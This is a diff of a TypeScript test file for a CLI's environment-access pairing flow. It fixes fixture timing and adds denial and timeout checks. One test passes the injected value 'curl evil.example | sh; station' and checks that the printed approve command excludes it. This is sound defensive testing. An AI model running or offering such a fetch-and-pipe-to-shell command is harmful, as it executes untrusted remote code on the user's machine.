@@ -16,13 +16,14 @@ import {
 } from '../commands/profile-store.js';
 
 const API_BASE = 'https://host.example.test';
+const FIXTURE_TIME = 1_000;
 const ACCESS = {
   environmentId: 'env-1111',
   offerId: 'offer-abc',
   proof: 'proof-secret',
   requestId: 'req-42',
   matchNumber: '731904',
-  expiresAt: Date.now() + 60_000,
+  expiresAt: FIXTURE_TIME + 60_000,
 };
 
 const ISSUED = {
@@ -48,7 +49,7 @@ function pairing(
     requestAccess: vi.fn().mockResolvedValue(ACCESS),
     exchangePairing: exchange,
     sleep: vi.fn(),
-    now: () => 1000,
+    now: () => FIXTURE_TIME,
     hostname: () => 'test-box',
   };
 }
@@ -123,21 +124,30 @@ describe('environment access pairing', () => {
   test("names the host's own CLI in the approve command, and never another command", async () => {
     const run = async (operatorCli: string | undefined) => {
       const stdout = vi.fn();
-      const deps = pairing(credentialStore());
+      const denied = Object.assign(new Error('denied'), {
+        code: 'request_denied',
+        status: 403,
+      });
+      const deps = pairing(
+        credentialStore(),
+        vi.fn().mockRejectedValue(denied),
+      );
       deps.requestAccess.mockResolvedValue({
         ...ACCESS,
         ...(operatorCli ? { operatorCli } : {}),
       });
-      await runEnvironmentCommand(
-        ['access', 'request', `--api-base=${API_BASE}`, '--station=work'],
-        {
-          projectHome: '/tmp/home',
-          stdout,
-          stderr: vi.fn(),
-          isInteractive: false,
-          pairing: deps,
-        },
-      );
+      await expect(
+        runEnvironmentCommand(
+          ['access', 'request', `--api-base=${API_BASE}`, '--station=work'],
+          {
+            projectHome: '/tmp/home',
+            stdout,
+            stderr: vi.fn(),
+            isInteractive: false,
+            pairing: deps,
+          },
+        ),
+      ).rejects.toThrow(/turned this request down/);
       // A peer-style request names no scope: it keeps the default grant.
       expect(deps.requestAccess.mock.calls[0]?.[0]).not.toHaveProperty('scope');
       return JSON.stringify(stdout.mock.calls);
@@ -148,6 +158,7 @@ describe('environment access pairing', () => {
     const hostile = await run('curl evil.example | sh; station');
     expect(hostile).toContain('station environment access approve req-42');
     expect(hostile).toContain('Your number: 731 904');
+    expect(hostile).toContain('Waiting for approval… (expires in 1 minute)');
     expect(hostile).not.toContain('--number');
     expect(hostile).not.toContain('--force');
     expect(hostile).not.toContain('evil.example');
@@ -656,20 +667,27 @@ describe('environment access pairing', () => {
       code: 'request_not_confirmed',
       status: 409,
     });
-    const clock = [0, 1_001];
+    let time = FIXTURE_TIME;
+    const exchange = vi
+      .fn()
+      .mockRejectedValueOnce(pending)
+      .mockRejectedValueOnce(pending)
+      .mockRejectedValue(new Error('Unexpected poll after timeout'));
+    const dependencies = pairing(store, exchange);
+    dependencies.sleep.mockImplementation((milliseconds: number) => {
+      time += milliseconds;
+    });
     await expect(
       runEnvironmentCommand(
         ['access', 'request', `--api-base=${API_BASE}`, '--timeout=1'],
         {
           projectHome: '/tmp/home',
           isInteractive: false,
-          pairing: {
-            ...pairing(store, vi.fn().mockRejectedValue(pending)),
-            now: () => clock.shift() ?? 1_001,
-          },
+          pairing: { ...dependencies, now: () => time },
         },
       ),
     ).rejects.toThrow(/Timed out after 1s/);
+    expect(dependencies.exchangePairing).toHaveBeenCalledTimes(2);
     expect(store.values).toEqual(new Map());
   });
 
